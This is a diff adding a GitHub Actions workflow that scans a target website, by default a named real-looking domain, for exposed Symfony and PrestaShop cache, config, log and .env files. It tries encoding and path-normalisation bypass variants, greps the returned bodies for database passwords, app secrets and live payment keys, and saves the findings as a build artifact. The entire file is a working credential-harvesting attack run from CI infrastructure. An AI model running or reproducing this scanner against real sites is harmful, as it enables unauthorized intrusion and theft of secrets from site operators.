@@ -1,0 +1,103 @@
+name: cacheprobe14583
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: 'host'
+        required: false
+        default: 'subsonic.com'
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: run
+        run: |
+          set -u
+          H="${{ inputs.host }}"
+          echo "egress=$(curl -s --max-time 12 https://ifconfig.me/ip) host=$H"
+          UA='Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36'
+          PATHS='/ /index.php /robots.txt /admin2026/
+/var/cache/prod/ /var/cache/ /var/cache/dev/ /var/cache/prod/pools/
+/var/cache/prod/appParameters.php
+/var/cache/prod/appParameters.php.bak
+/var/cache/prod/appParameters.php~
+/var/cache/prod/appParameters.php.old
+/var/cache/prod/appParameters.php.tmp
+/var/cache/prod/AppParameters.php
+/var/cache/prod/App_KernelProdContainer.php
+/var/cache/prod/App_KernelProdContainer.php.bak
+/var/cache/prod/App_KernelProdContainer.xml
+/var/cache/prod/srcApp_KernelProdContainer.php
+/var/cache/prod/srcApp_KernelProdContainer.xml
+/var/cache/prod/Container.php
+/var/cache/prod/ProjectServiceContainer.php
+/var/cache/prod/App_KernelProdDebugContainer.php
+/var/cache/prod/App_KernelProdDebugContainer.xml
+/var/cache/dev/App_KernelDevDebugContainer.php
+/var/cache/dev/App_KernelDevDebugContainer.xml
+/var/cache/dev/appDevDebugProjectContainer.php
+/var/cache/dev/appDevDebugProjectContainer.xml
+/var/cache/dev/srcApp_KernelDevDebugContainer.xml
+/var/cache/dev/srcApp_KernelDevDebugContainer.php
+/var/cache/dev/appDevDebugProjectContainer.php.bak
+/var/cache/dev/srcApp_KernelDevDebugContainer.xml.bak
+/var/log/prod.log
+/var/logs/prod.log
+/var/logs/dev.log
+/var/logs/prod-2026-12-11.log
+/var/logs/prod-2026-12-10.log
+/var/logs/prod-2026-12.log
+/app/config/config.yml
+/app/config/config_prod.yml
+/app/config/parameters.yml
+/app/config/parameters.yml.dist
+/app/config/parameters.php
+/app/config/config_shop.yml
+/config/xml/default_country_modules_list.xml
+/config/settings.inc.php
+/.env.local.php
+/.env.prod.php
+/.env.dist
+/install/
+/install/index.php
+/admin2026/autoupgrade/
+/admin2026/autoupgrade/backup/
+/admin2026/autoupgrade/tmp/
+/translations/
+/img/tmp/
+/upload/
+/files/
+/var//cache/prod/appParameters.php
+/./var/cache/prod/appParameters.php
+/%76ar/cache/prod/appParameters.php
+/var/cache/prod/appParameters%2ephp
+/var/cache/prod/appParameters.php%20
+/var/cache/prod/appParameters.php/.css
+/var/cache/prod/appParameters.php;.css
+/var/cache/prod/App_KernelProdContainer.xml%20
+/VAR/cache/prod/appParameters.php'
+          : > /tmp/out.txt
+          for P in $PATHS; do
+            tmp=$(mktemp); hd=$(mktemp)
+            code=$(curl -sk -m 20 --path-as-is -o "$tmp" -D "$hd" -w '%{http_code}' -H "User-Agent: $UA" "https://$H$P" 2>/dev/null) || code=ERR
+            sz=$(wc -c < "$tmp" 2>/dev/null || echo 0)
+            ct=$(grep -i '^content-type:' "$hd" | tr -d '\r' | cut -c15-60)
+            loc=$(grep -i '^location:' "$hd" | tr -d '\r' | cut -c11-120)
+            echo "R|$code|$sz|$ct|$P|$loc" >> /tmp/out.txt
+            if [ "$code" = "200" ] && [ "$sz" -lt 400000 ] && [ "$sz" -gt 0 ]; then
+              echo "===BODY $P ($sz)===" >> /tmp/out.txt
+              head -c 2500 "$tmp" | tr -d '\000' >> /tmp/out.txt
+              echo "" >> /tmp/out.txt
+              head -c 400000 "$tmp" | grep -aoiE '(DB_PASSWORD|DB_USER|DB_HOST|database_password|database_user|APP_SECRET|MAILER_DSN|sk_live_|pk_live_|webhook_secret|password|secret|_server|_database)[^,;<>"]{0,80}' | head -25 >> /tmp/out.txt
+              echo "===/BODY===" >> /tmp/out.txt
+            fi
+            rm -f "$tmp" "$hd"
+            sleep 1
+          done
+          echo "=== done egress=$(curl -s --max-time 10 https://ifconfig.me/ip)" >> /tmp/out.txt
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: cache14583
+          path: /tmp/out.txt
